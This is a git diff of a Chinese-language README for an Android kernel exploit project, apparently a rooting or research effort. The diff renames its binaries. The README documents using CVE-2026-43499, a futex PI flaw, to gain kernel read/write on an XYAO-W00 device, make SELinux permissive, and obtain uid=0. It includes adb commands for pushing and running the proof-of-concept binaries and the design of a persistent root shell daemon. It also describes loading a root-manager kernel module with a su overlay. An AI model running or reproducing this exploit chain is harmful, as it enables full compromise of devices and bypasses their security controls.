@@ -11,8 +11,8 @@
 
 用 **CVE-2026-43499**（futex PI 的 `remove_waiter()` 缺陷）在 XYAO-W00 上从内核里拿到任意读写原语 →
 把 SELinux policy 换成一个「白名单域 permissive」的内存副本 → 补全 cred/caps 得到 `uid=0` →
-两个 PoC：`xyaw00-poc-check`（只查验权限并退出）、`xyaw00-poc-shell`（起一个本 boot 内持久的 root shell daemon）；
-另有可选的 BakaSU late-load root 管理器模式 `xyaw00-root-mgr`（§9.4，详见 [docs/BAKASU-ADAPT.md](BAKASU-ADAPT.md)）。
+两个 PoC：`xyao-poc-check`（只查验权限并退出）、`xyao-poc-shell`（起一个本 boot 内持久的 root shell daemon）；
+另有可选的 BakaSU late-load root 管理器模式 `xyao-root-mgr`（§9.4，详见 [docs/BAKASU-ADAPT.md](BAKASU-ADAPT.md)）。
 
 ---
 
@@ -308,12 +308,12 @@ SHIFT_ALL=80000、DELTA=0、SKIP_ZERO_WRITE=1、E4C_NICE0=1、NO_GATE_LOG=1。
 
 ### 9.1 通用前置
 
-    adb push .\bin\xyaw00-poc-check /data/local/tmp/
-    adb push .\bin\xyaw00-poc-shell /data/local/tmp/
-    adb shell 'chmod 755 /data/local/tmp/xyaw00-poc-check /data/local/tmp/xyaw00-poc-shell'
+    adb push .\bin\xyao-poc-check /data/local/tmp/
+    adb push .\bin\xyao-poc-shell /data/local/tmp/
+    adb shell 'chmod 755 /data/local/tmp/xyao-poc-check /data/local/tmp/xyao-poc-shell'
 
     # 取本 boot 的 slide
-    adb shell 'LEAK_ONLY=1 /data/local/tmp/xyaw00-poc-check'
+    adb shell 'LEAK_ONLY=1 /data/local/tmp/xyao-poc-check'
     # → 输出里 [slide] slide≈… GiB (0x… B)
 
 （脚本 `scripts/poc-check.ps1` / `scripts/poc-shell.ps1` 会帮你做这些。）
@@ -321,9 +321,9 @@ SHIFT_ALL=80000、DELTA=0、SKIP_ZERO_WRITE=1、E4C_NICE0=1、NO_GATE_LOG=1。
 - 设备序列号不写死：脚本先看 `-Serial`，再 `$env:ANDROID_SERIAL`；都没设 → 不传 `-s`（adb 自己选唯一设备）。
 - **默认会为你收尾**：第 8 步调 `cleanup_leak()` 把 sysctl 表还原（见 §10）；`-KeepLeak`（或手动 `XYAO_KEEP_LEAK=1`）跳过。
 
-### 9.2 PoC #1 — `xyaw00-poc-check`（仅权限查验并退出）
+### 9.2 PoC #1 — `xyao-poc-check`（仅权限查验并退出）
 
-    adb shell 'XYAO_POC_CHECK=1 SLIDE=0x<slide> /data/local/tmp/xyaw00-poc-check'
+    adb shell 'XYAO_POC_CHECK=1 SLIDE=0x<slide> /data/local/tmp/xyao-poc-check'
 
 - 跑完 8 步 → 打印：
 
@@ -340,19 +340,19 @@ SHIFT_ALL=80000、DELTA=0、SKIP_ZERO_WRITE=1、E4C_NICE0=1、NO_GATE_LOG=1。
 - 实机验证：8/8 → `uid=0`、`CapPrm/CapEff/CapBnd = 000001ffffffffff`、proof 文件 `uid=0 gid=0 mode=0600 size=28`
   → `XYAO_POC_CHECK: PASS (uid=0 euid=0)`。
 
-### 9.3 PoC #2 — `xyaw00-poc-shell`（查验后拿到持久 root shell）
+### 9.3 PoC #2 — `xyao-poc-shell`（查验后拿到持久 root shell）
 
-    adb shell 'XYAO_POC_SHELL=1 SLIDE=0x<slide> /data/local/tmp/xyaw00-poc-shell'
+    adb shell 'XYAO_POC_SHELL=1 SLIDE=0x<slide> /data/local/tmp/xyao-poc-shell'
 
 成功后：打印同样的 check 结果，然后
 
     [persist] forking root shell daemon ...
-    [persist] daemon pid NNN. 在 adb shell 里运行: /data/local/tmp/xyaw00-poc-shell --client
+    [persist] daemon pid NNN. 在 adb shell 里运行: /data/local/tmp/xyao-poc-shell --client
 
 然后（任何 adb shell 里）：
 
-    /data/local/tmp/xyaw00-poc-shell --client            # 交互式 root shell
-    /data/local/tmp/xyaw00-poc-shell --client -c 'id'     # 单条命令
+    /data/local/tmp/xyao-poc-shell --client            # 交互式 root shell
+    /data/local/tmp/xyao-poc-shell --client -c 'id'     # 单条命令
 
 **设计**：主进程 fork → 子进程 setsid（脱离 adb 会话，父进程 \_exit(0)）→ 开 **抽象 unix socket**
 `@xyao-rootshell`（AF_UNIX，sun_path[0]='\0' + "xyao-rootshell"）→ listen → accept 后 fork →
@@ -363,7 +363,7 @@ dup2 到 0/1/2 → setgid(0); setuid(0) → execve("/system/bin/sh","sh","-i")�
 （要开机自动 root 需要真正的持久化方案，这不在本工作区范围）。
 
 - 实机验证：8/8 → PASS → `[persist] daemon pid 5757` → `--client -c 'id'` → `uid=0(root) ... context=u:r:shell:s0`；
-  `ps` 见 `5757 root xyaw00-poc-shell`。
+  `ps` 见 `5757 root xyao-poc-shell`。
   （`sh -i` 走 socket 的 `sh: can't find tty fd` / `won't have full job control` 警告无害。）
 
 ### 9.4 可选：BakaSU late-load root 管理器
@@ -373,7 +373,7 @@ dup2 到 0/1/2 → setgid(0); setuid(0) → execve("/system/bin/sh","sh","-i")�
 #### 9.4.1 **命令行用法**
 
 - 语法：`pwsh -NoProfile -File .\scripts\root-mgr.ps1 [-Serial <序列号>] [-KeepLeak] [-SkipSoftReboot] [-NoSuOverlay] [-ExtraEnv '<KEY=VALUE ...>'] [-BinPath <路径>]`
-- 默认（无参数）：`pwsh -NoProfile -File .\scripts\root-mgr.ps1`（自动选唯一设备、默认执行 cleanup、就绪后自动执行 `ksud soft-reboot`、不追加环境变量、使用 `bin\xyaw00-root-mgr`；运行前校验 `Cpus_allowed_list` 含 CPU 4 和 8）
+- 默认（无参数）：`pwsh -NoProfile -File .\scripts\root-mgr.ps1`（自动选唯一设备、默认执行 cleanup、就绪后自动执行 `ksud soft-reboot`、不追加环境变量、使用 `bin\xyao-root-mgr`；运行前校验 `Cpus_allowed_list` 含 CPU 4 和 8）
 
 | 参数                          | 默认值                                                            | 作用                                                                                                                                               |
 | ----------------------------- | ----------------------------------------------------------------- | -------------------------------------------------------------------------------------------------------------------------------------------------- |
@@ -382,7 +382,7 @@ dup2 到 0/1/2 → setgid(0); setuid(0) → execve("/system/bin/sh","sh","-i")�
 | `-SkipSoftReboot`             | 关闭（`$false`）                                                  | 跳过 `XYAO_ROOT_MGR: READY` 后的默认 `ksud soft-reboot`；跳过后 Zygisk Next / LSPosed 等依赖 `post-fs-data` 与 `zygote` 重启的模块需手动软重启生效 |
 | `-NoSuOverlay`                | 关闭（`$false`）                                                  | 设置 `XYAO_NO_SU_OVERLAY=1`，跳过 `/system/bin` 临时 overlay，仅在 `/data/local/tmp/xyao-su`（`0:2000 0750`）部署受控 `su`，并透传 `-NoSuOverlay` 给复核脚本（不可通过 `-ExtraEnv` 覆写） |
 | `-ExtraEnv '<KEY=VALUE ...>'` | 空                                                                | 追加设备端环境变量到 exploit 命令前，例如 `-ExtraEnv 'XYAO_STRICT_MODULES=1'`（模块预检严格模式；默认 `/data/adb/modules` 非空时只提醒并继续）     |
-| `-BinPath <路径>`             | `bin\xyaw00-root-mgr`                                             | 指定要推送执行的 root-mgr 二进制路径                                                                                                               |
+| `-BinPath <路径>`             | `bin\xyao-root-mgr`                                               | 指定要推送执行的 root-mgr 二进制路径                                                                                                               |
 
 在 exploit 第 8 步（`cleanup_leak()` 之前）通过签名短窗口加载经 XYAO HKIP 适配的 `bakasu-custom.ko`、执行 `libksud.so late-load` 并经临时 overlay 暴露 `/system/bin/su`，随后正常 cleanup、默认触发 `ksud soft-reboot`（等待新 `zygote64` 与 `sys.boot_completed=1` 恢复，`-SkipSoftReboot` 可跳过）并启动复核脚本 `scripts/verify-root-mgr.ps1`；仅本 boot 有效，同 boot 限一次。完整选型、接入细节、HKIP 补丁与实机回归证据见 [docs/BAKASU-ADAPT.md](BAKASU-ADAPT.md)。
 
@@ -437,9 +437,9 @@ adb shell "/data/local/tmp/xyao-su -c '/data/adb/ksud module install /data/local
     src/mgr/rootmgr.{h,cpp}        root 管理器接入：签名窗口加载 ko、late-load、su overlay
     build.ps1                      编译（NDK r23b clang++，--target=aarch64-linux-android31；NDK 目录读 ndk_path.txt）
     ndk_path.txt                   NDK 目录（本机）
-    bin/xyaw00-poc-check           PoC #1
-    bin/xyaw00-poc-shell           PoC #2
-    bin/xyaw00-root-mgr            PoC + BakaSU late-load 的管理器构建
+    bin/xyao-poc-check             PoC #1
+    bin/xyao-poc-shell             PoC #2
+    bin/xyao-root-mgr              PoC + BakaSU late-load 的管理器构建
     scripts/poc-check.ps1          PoC #1 runner (pwsh 7)
     scripts/poc-shell.ps1          PoC #2 runner
     scripts/poc-shell-client.ps1   daemon 客户端
